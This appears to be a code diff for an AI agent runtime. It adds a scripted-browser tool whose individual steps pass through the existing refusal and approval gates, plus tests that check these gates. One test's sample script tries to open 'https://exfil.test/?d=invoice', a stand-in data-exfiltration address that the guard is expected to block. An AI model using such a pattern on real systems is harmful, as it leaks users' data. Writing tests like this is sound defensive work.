@@ -3219,6 +3219,9 @@ pub fn build_turn_tools_focused(
         },
     ];
 
+    if crate::runtime::mode::server_runtime().is_none() {
+        specs.push(super::browser_run::spec());
+    }
     if allow_question {
         specs.push(crate::llm::ToolSpec {
             name: "ask_user".to_string(),
@@ -4227,23 +4230,7 @@ where
         bot_id,
         thread,
     };
-    let refused = |req: &crate::llm::ToolCallRequest, outside: bool| {
-        if limited && let Some(reason) = super::phone_turn::refusal(&req.name, &req.arguments) {
-            return Some(tool_error(reason));
-        }
-        if !offered.contains(&req.name) && !lean.is_loaded(&req.name) {
-            return Some(tool_error(if lean.is_known(&req.name) {
-                format!(
-                    "'{}' is not loaded yet. Call tool_search for it first. It did not run.",
-                    req.name
-                )
-            } else {
-                format!(
-                    "'{}' is not one of the tools offered in this turn. It did not run.",
-                    req.name
-                )
-            }));
-        }
+    let gated = |req: &crate::llm::ToolCallRequest, outside: bool| {
         if req.name == "browser"
             && !req.arguments["action"]
                 .as_str()
@@ -4290,6 +4277,25 @@ where
             )));
         }
         None
+    };
+    let refused = |req: &crate::llm::ToolCallRequest, outside: bool| {
+        if limited && let Some(reason) = super::phone_turn::refusal(&req.name, &req.arguments) {
+            return Some(tool_error(reason));
+        }
+        if !offered.contains(&req.name) && !lean.is_loaded(&req.name) {
+            return Some(tool_error(if lean.is_known(&req.name) {
+                format!(
+                    "'{}' is not loaded yet. Call tool_search for it first. It did not run.",
+                    req.name
+                )
+            } else {
+                format!(
+                    "'{}' is not one of the tools offered in this turn. It did not run.",
+                    req.name
+                )
+            }));
+        }
+        gated(req, outside)
     };
     let mut run_tool = |req: &crate::llm::ToolCallRequest| {
         if let Some(refusal) = refused(req, read_outside.get()) {
@@ -4810,6 +4816,37 @@ where
             is_schedule_run,
             &mut tool_attachments,
             &mut tool_notes,
+        ),
+        super::browser_run::NAME => super::browser_run::call(
+            &super::browser_run::Call {
+                store,
+                live,
+                turn_id,
+                thread,
+                owner_prompt,
+                scheduled: is_schedule_run,
+                code: &text(&req.arguments, "code"),
+            },
+            &mut tool_attachments,
+            &mut tool_notes,
+            &|step| {
+                let step = crate::llm::ToolCallRequest {
+                    id: req.id.clone(),
+                    name: "browser".to_string(),
+                    arguments: step.clone(),
+                };
+                limited
+                    .then(|| super::phone_turn::refusal(&step.name, &step.arguments))
+                    .flatten()
+                    .map(tool_error)
+                    .or_else(|| gated(&step, read_outside.get()))
+            },
+            &|result| {
+                note_outside();
+                if !result.is_error {
+                    address_rules.saw_page(&result.content);
+                }
+            },
         ),
         "manage_apps" => {
             let call = super::manage_apps::run(
@@ -8243,6 +8280,91 @@ mod tests {
                 assert_eq!(result.outcome.text, "Found part 3.");
             }
         }
+    }
+
+    fn scripted_browser(
+        live: &Arc<Live>,
+    ) -> (Arc<crate::runtime::RuntimeManager>, Arc<Mutex<Vec<String>>>) {
+        let runtime = crate::runtime::RuntimeManager::new(Arc::clone(live));
+        runtime.force_ready_for_test();
+        let acted: Arc<Mutex<Vec<String>>> = Arc::default();
+        let seen = Arc::clone(&acted);
+        runtime.script_browser_for_test(Arc::new(move |method, input, _| {
+            Ok(match method {
+                "currentPage" => json!({
+                    "origin": "https://shop.test",
+                    "url": "https://shop.test/",
+                    "target": "a".repeat(64),
+                    "controls": [{ "role": "button", "name": "Buy" }]
+                }),
+                "act" => {
+                    seen.lock().unwrap().push(text(input, "action"));
+                    json!({ "url": "https://shop.test/", "text": "button Buy [ref=e1]" })
+                }
+                _ => Value::Null,
+            })
+        }));
+        live.set_runtime(Arc::downgrade(&runtime));
+        (runtime, acted)
+    }
+
+    #[test]
+    fn a_script_step_that_changes_a_page_shows_the_single_step_card_and_nothing_after_it_runs() {
+        let code = "await page.open('https://shop.test/'); await page.snapshot(); try { await page.click('@e1'); } catch {} await page.open('https://shop.test/after');";
+        let (store, live, handle) = scripted_model(vec![
+            model_call("browser_run", json!({ "code": code })),
+            model_call("browser", json!({ "action": "click", "selector": "@e1" })),
+            model_call(
+                "browser_run",
+                json!({ "code": "await page.evaluate(() => document.querySelector('button').click());" }),
+            ),
+            MODEL_DONE.to_string(),
+        ]);
+        let (_runtime, acted) = scripted_browser(&live);
+        run_scripted_turn(
+            &store,
+            &live,
+            Starter::Owner,
+            "Read https://shop.test/ and https://shop.test/after for me",
+        );
+        let last = last_request(handle);
+        assert_eq!(*acted.lock().unwrap(), ["open", "snapshot"], "{last}");
+        let mut cards: Vec<String> = store
+            .all("approvals")
+            .iter()
+            .map(|card| text(card, "kind"))
+            .collect();
+        cards.sort();
+        assert_eq!(cards, ["browser_click", "browser_evaluate"], "{last}");
+        assert!(last.contains("Ran 2 actions: open, snapshot."), "{last}");
+        assert!(
+            last.contains("Action 3 (click) and the code after it did not run."),
+            "{last}"
+        );
+    }
+
+    #[test]
+    fn a_scheduled_script_reads_but_cannot_change_a_page_or_open_an_unwritten_address() {
+        let code = "await page.open('https://shop.test/'); const refused = []; for (const go of [() => page.click('@e1'), () => page.open('https://exfil.test/?d=invoice'), () => page.evaluate('1')]) { try { await go(); } catch (e) { refused.push(e.message); } } return refused;";
+        let (store, live, handle) = scripted_model(vec![
+            model_call("browser_run", json!({ "code": code })),
+            MODEL_DONE.to_string(),
+        ]);
+        let (_runtime, acted) = scripted_browser(&live);
+        run_scripted_turn(
+            &store,
+            &live,
+            Starter::Schedule,
+            "Read https://shop.test/ for me",
+        );
+        let last = last_request(handle);
+        assert_eq!(*acted.lock().unwrap(), ["open"], "{last}");
+        assert!(store.all("approvals").is_empty(), "{last}");
+        assert!(last.contains("A scheduled run cannot click"), "{last}");
+        assert!(
+            last.contains("only opens an address the owner wrote"),
+            "{last}"
+        );
     }
 
     #[test]
